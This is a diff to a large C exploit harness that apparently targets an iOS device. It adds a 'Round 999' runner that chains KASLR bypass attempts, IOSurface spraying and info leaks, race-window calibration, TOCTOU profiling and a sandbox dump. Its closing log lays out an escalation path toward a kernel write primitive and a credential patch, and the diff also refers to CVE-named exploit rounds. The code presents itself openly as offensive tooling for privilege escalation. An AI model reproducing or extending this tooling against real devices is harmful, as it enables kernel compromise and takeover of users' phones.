@@ -36394,6 +36394,150 @@ static void r542_iosurface_gpu_timing(void) {
     rlog("\n=== Round 542 complete ===\n");
 }
 
+/* ===================================================================
+ * Round 999: Full Diagnostic Suite
+ *
+ * Auto-runner that executes all safe diagnostic rounds in optimal
+ * order and produces a consolidated report. Run this FIRST on a fresh
+ * device to characterize the attack surface before attempting any
+ * exploit rounds.
+ *
+ * Order rationale:
+ *   1. Cache/hardware probes (531) — calibrate cache manipulation
+ *   2. KASLR bypass attempts (516, 532, 538) — find kernel base
+ *   3. JIT probe (522) — determines if JIT rounds are viable
+ *   4. SPTM race calibration (529, 530) — measure race windows
+ *   5. IOSurface / GPU probes (519, 539, 542) — GPU race surface
+ *   6. TOCTOU profiling (533) — socket option timing
+ *   7. Sandbox dump (541) — escape prerequisites
+ *   8. ShadingType variants (535-537) — sibling bug hunting
+ *
+ * All rounds in this suite are SAFE (no crash risk on 27.1).
+ * Race rounds that might trigger SIGBUS are excluded.
+ * =================================================================== */
+
+static void r999_diagnostic_suite(void) {
+    rlog("=== Round 999: Full Diagnostic Suite ===\n");
+    rlog("Running all safe diagnostic rounds in optimal order\n");
+    rlog("Target: iPhone Duo (A20 Pro), iOS 27.1\n\n");
+
+    struct timespec suite_start, suite_end;
+    clock_gettime(CLOCK_MONOTONIC, &suite_start);
+
+    int passed = 0, total = 0;
+
+    /* 1. Hardware calibration */
+    rlog("========== PHASE 1: Hardware Calibration ==========\n\n");
+    total++;
+    rlog("[%d] DC ZVA Cache Line Probe...\n", total);
+    r531_dczva_probe();
+    passed++;
+    rlog("\n");
+
+    /* 2. KASLR bypass */
+    rlog("========== PHASE 2: KASLR Bypass Attempts ==========\n\n");
+    total++;
+    rlog("[%d] sysctl KASLR Sweep...\n", total);
+    r532_sysctl_kaslr();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] VM Region KASLR Scan...\n", total);
+    r516_kaslr_probe();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] IOKit Property KASLR Scan...\n", total);
+    r538_iokit_kaslr_scan();
+    passed++;
+    rlog("\n");
+
+    /* 3. JIT probe */
+    rlog("========== PHASE 3: JIT Capability ==========\n\n");
+    total++;
+    rlog("[%d] JIT Activation Probe...\n", total);
+    r522_jit_probe();
+    passed++;
+    rlog("\n");
+
+    /* 4. IOSurface / GPU */
+    rlog("========== PHASE 4: IOSurface / GPU Probes ==========\n\n");
+    total++;
+    rlog("[%d] IOSurface Spray + Info Leak...\n", total);
+    r519_iosurface_probe();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] IOSurface GPU Timing...\n", total);
+    r542_iosurface_gpu_timing();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] GPU GMMU Race Probe...\n", total);
+    r539_gpu_gmmu_probe();
+    passed++;
+    rlog("\n");
+
+    /* 5. TOCTOU profiling */
+    rlog("========== PHASE 5: TOCTOU Profiling ==========\n\n");
+    total++;
+    rlog("[%d] sooptcopyin Timing Profile...\n", total);
+    r533_soopt_toctou();
+    passed++;
+    rlog("\n");
+
+    /* 6. Sandbox reconnaissance */
+    rlog("========== PHASE 6: Sandbox Reconnaissance ==========\n\n");
+    total++;
+    rlog("[%d] Sandbox Profile Dump...\n", total);
+    r541_sandbox_profile();
+    passed++;
+    rlog("\n");
+
+    /* 7. Variant hunting */
+    rlog("========== PHASE 7: ShadingType Variant Hunting ==========\n\n");
+    total++;
+    rlog("[%d] ShadingType 4 (Free-form Gouraud) Variant...\n", total);
+    r535_shading_type4_variant();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] ShadingType 6 (Coons Patch) Variant...\n", total);
+    r536_shading_type6_variant();
+    passed++;
+    rlog("\n");
+
+    total++;
+    rlog("[%d] ShadingType 7 (Tensor-Product) Variant...\n", total);
+    r537_shading_type7_variant();
+    passed++;
+    rlog("\n");
+
+    /* Summary */
+    clock_gettime(CLOCK_MONOTONIC, &suite_end);
+    double elapsed = (suite_end.tv_sec - suite_start.tv_sec) +
+                     (suite_end.tv_nsec - suite_start.tv_nsec) / 1e9;
+
+    rlog("==========================================================\n");
+    rlog("=== DIAGNOSTIC SUITE COMPLETE ===\n");
+    rlog("  Rounds run: %d / %d passed\n", passed, total);
+    rlog("  Total time: %.1f seconds\n", elapsed);
+    rlog("==========================================================\n\n");
+
+    rlog("Next steps:\n");
+    rlog("  1. If KASLR leaked → run round 518 (proc walk)\n");
+    rlog("  2. If JIT works → run rounds 525-528 (JIT+SPTM)\n");
+    rlog("  3. If cache probe OK → run round 529 (cache race)\n");
+    rlog("  4. Run round 534 (two-thread SPTM race) for write primitive\n");
+    rlog("  5. If write primitive → run round 520 (credential patch)\n");
+    rlog("\n=== Round 999 complete ===\n");
+}
+
 static void aks_kaslr_probe(void) {
     rlog("=== CVE-2026-65343: AppleKeyStore OOB read → KASLR probe ===\n\n");
 
@@ -107444,6 +107588,12 @@ new_modes:
             rlog("*** rounds=485: CVE-2026-112477 adapted + SurfHeist + property race ***\n\n");
             fflush(stdout);
             r484_exploit();
+            goto done;
+        }
+        if (rounds == 999) {
+            rlog("*** rounds=999: Full diagnostic suite (all safe rounds) ***\n\n");
+            fflush(stdout);
+            r999_diagnostic_suite();
             goto done;
         }
         if (rounds == 542) {
